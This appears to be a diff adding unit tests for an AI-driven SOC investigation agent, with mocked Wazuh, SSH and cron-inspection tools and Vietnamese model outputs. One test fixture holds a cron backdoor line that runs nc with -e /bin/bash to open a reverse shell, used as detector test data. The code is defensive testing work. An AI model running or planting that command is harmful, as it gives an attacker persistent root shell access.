@@ -217,6 +217,163 @@ class TestReactMultiStepUpgrade(unittest.TestCase):
         self.assertFalse(run["conclusion"].get("fallback", False))
         self.assertEqual(run["conclusion"]["verdict"], "malicious_activity_likely")
 
+    def test_conclusion_missing_optional_missing_data_succeeds(self):
+        responses = [
+            {"thought": "B1", "action": "call_tool", "tool": "query_wazuh_history", "args": {}, "reason": "r1"},
+            {"thought": "B2", "action": "call_tool", "tool": "check_ssh_config", "args": {}, "reason": "r2"},
+            {"thought": "B3", "action": "call_tool", "tool": "inspect_cron_persistence", "args": {}, "reason": "r3"},
+            {
+                "thought": "Phát hiện cron backdoor.",
+                "action": "conclude",
+                "verdict": "malicious_activity_likely",
+                "severity": "critical",
+                "confidence": "high",
+                "summary": "Tìm thấy /etc/cron.d/backdoor.",
+                "evidence": ["/etc/cron.d/backdoor"],
+                "recommended_actions": ["Xóa tệp backdoor"],
+            },
+        ]
+        mock_tools = {
+            "query_wazuh_history": lambda **kw: {"tool": "query_wazuh_history", "status": "ok", "data": {}},
+            "check_ssh_config": lambda **kw: {"tool": "check_ssh_config", "status": "ok", "data": {}},
+            "inspect_cron_persistence": lambda **kw: {"tool": "inspect_cron_persistence", "status": "ok", "data": {"suspicious_cron_jobs": [{"source": "/etc/cron.d/backdoor"}]}},
+        }
+        with tempfile.TemporaryDirectory() as tmpdir:
+            orig = os.environ.get("SOC_RUNS_DIR")
+            os.environ["SOC_RUNS_DIR"] = tmpdir
+            try:
+                with patch.dict("core.agent.TOOLS", mock_tools, clear=False):
+                    run = agent.investigate({"rule": "wazuh_rule_5402", "src_ip": "198.51.100.40"}, client=_ScriptedMultiToolClient(responses), verbose=False)
+            finally:
+                if orig is None:
+                    os.environ.pop("SOC_RUNS_DIR", None)
+                else:
+                    os.environ["SOC_RUNS_DIR"] = orig
+        self.assertFalse(run["conclusion"].get("fallback", False))
+        self.assertEqual(run["conclusion"]["verdict"], "malicious_activity_likely")
+        self.assertEqual(run["conclusion"]["missing_data"], [])
+
+    def test_conclusion_without_action_key_when_must_conclude_succeeds(self):
+        responses = [
+            {"thought": "B1", "action": "call_tool", "tool": "query_wazuh_history", "args": {}, "reason": "r1"},
+            {"thought": "B2", "action": "call_tool", "tool": "check_ssh_config", "args": {}, "reason": "r2"},
+            {
+                "thought": "Tổng hợp đủ bằng chứng.",
+                "verdict": "malicious_activity_likely",
+                "severity": "high",
+                "confidence": "high",
+                "summary": "Brute force xác nhận.",
+                "evidence": ["e1"],
+                "missing_data": [],
+                "recommended_actions": ["Chặn IP"],
+            },
+        ]
+        mock_tools = {
+            "query_wazuh_history": lambda **kw: {"tool": "query_wazuh_history", "status": "ok", "data": {}},
+            "check_ssh_config": lambda **kw: {"tool": "check_ssh_config", "status": "ok", "data": {}},
+        }
+        with tempfile.TemporaryDirectory() as tmpdir:
+            orig = os.environ.get("SOC_RUNS_DIR")
+            os.environ["SOC_RUNS_DIR"] = tmpdir
+            try:
+                with patch.dict("core.agent.TOOLS", mock_tools, clear=False):
+                    run = agent.investigate({"rule": "wazuh_rule_5402", "src_ip": "198.51.100.41"}, client=_ScriptedMultiToolClient(responses), verbose=False, max_steps=2, min_steps=2)
+            finally:
+                if orig is None:
+                    os.environ.pop("SOC_RUNS_DIR", None)
+                else:
+                    os.environ["SOC_RUNS_DIR"] = orig
+        self.assertFalse(run["conclusion"].get("fallback", False))
+        self.assertEqual(run["conclusion"]["verdict"], "malicious_activity_likely")
+
+    def test_inspect_cron_persistence_puts_suspicious_first(self):
+        from telemetry import tools as tel_tools
+
+        def fake_cmd(cmd):
+            if "/etc/crontab" in cmd:
+                return ("SHELL=/bin/sh\n17 * * * * root cd / && run-parts --report /etc/cron.hourly\n", "")
+            if "/etc/cron.d/*" in cmd:
+                return (
+                    "==> /etc/cron.d/backdoor <==\n"
+                    "* * * * * root nc 192.168.56.10 4444 -e /bin/bash -i\n",
+                    "",
+                )
+            return ("", "")
+
+        with patch.object(tel_tools, "run_fixed_command", side_effect=fake_cmd):
+            res = tel_tools.inspect_cron_persistence()
+        self.assertEqual(res["status"], "ok")
+        self.assertEqual(list(res["data"].keys())[0], "suspicious_cron_jobs")
+        self.assertTrue(any(j["source"] == "/etc/cron.d/backdoor" for j in res["data"]["suspicious_cron_jobs"]))
+
+    def test_ollama_connection_error_reports_real_reason_in_fallback(self):
+        from core.llm_client import LLMError
+
+        class _OfflineClient(_ScriptedMultiToolClient):
+            def generate(self, system, user):
+                self.calls += 1
+                raise LLMError("Không thể kết nối đến máy chủ Ollama tại 'http://127.0.0.1:11434/api/chat'.")
+
+        with tempfile.TemporaryDirectory() as tmpdir:
+            orig = os.environ.get("SOC_RUNS_DIR")
+            os.environ["SOC_RUNS_DIR"] = tmpdir
+            try:
+                run = agent.investigate(
+                    {"rule": "wazuh_rule_5402", "src_ip": "198.51.100.42"},
+                    client=_OfflineClient([]),
+                    verbose=False,
+                )
+            finally:
+                if orig is None:
+                    os.environ.pop("SOC_RUNS_DIR", None)
+                else:
+                    os.environ["SOC_RUNS_DIR"] = orig
+        self.assertEqual(run["tool_calls"], 0)
+        self.assertTrue(run["conclusion"].get("fallback", False))
+        self.assertIn("Không thể kết nối đến máy chủ Ollama", run["conclusion"]["summary"])
+        self.assertNotIn("giới hạn bước cho phép", run["conclusion"]["summary"])
+
+    def test_conclusion_verdict_synonym_normalized(self):
+        responses = [
+            {"thought": "B1", "action": "call_tool", "tool": "query_wazuh_history", "args": {}, "reason": "r1"},
+            {"thought": "B2", "action": "call_tool", "tool": "check_ssh_config", "args": {}, "reason": "r2"},
+            {
+                "thought": "Có tấn công rõ ràng.",
+                "action": "conclude",
+                "verdict": "likely_malicious",
+                "severity": "warning",
+                "confidence": "high",
+                "summary": "Xác nhận tấn công.",
+                "evidence": ["e1"],
+                "missing_data": [],
+                "recommended_actions": ["Chặn IP"],
+            },
+        ]
+        mock_tools = {
+            "query_wazuh_history": lambda **kw: {"tool": "query_wazuh_history", "status": "ok", "data": {}},
+            "check_ssh_config": lambda **kw: {"tool": "check_ssh_config", "status": "ok", "data": {}},
+        }
+        with tempfile.TemporaryDirectory() as tmpdir:
+            orig = os.environ.get("SOC_RUNS_DIR")
+            os.environ["SOC_RUNS_DIR"] = tmpdir
+            try:
+                with patch.dict("core.agent.TOOLS", mock_tools, clear=False):
+                    run = agent.investigate(
+                        {"rule": "wazuh_rule_5402", "src_ip": "198.51.100.43"},
+                        client=_ScriptedMultiToolClient(responses),
+                        verbose=False,
+                        max_steps=2,
+                        min_steps=2,
+                    )
+            finally:
+                if orig is None:
+                    os.environ.pop("SOC_RUNS_DIR", None)
+                else:
+                    os.environ["SOC_RUNS_DIR"] = orig
+        self.assertFalse(run["conclusion"].get("fallback", False))
+        self.assertEqual(run["conclusion"]["verdict"], "malicious_activity_likely")
+        self.assertEqual(run["conclusion"]["severity"], "medium")
+
     def test_build_system_prompt_only_replaces_step_limit(self):
         p5 = agent.build_system_prompt(5)
         self.assertIn("2 to 5 complementary tools", p5)
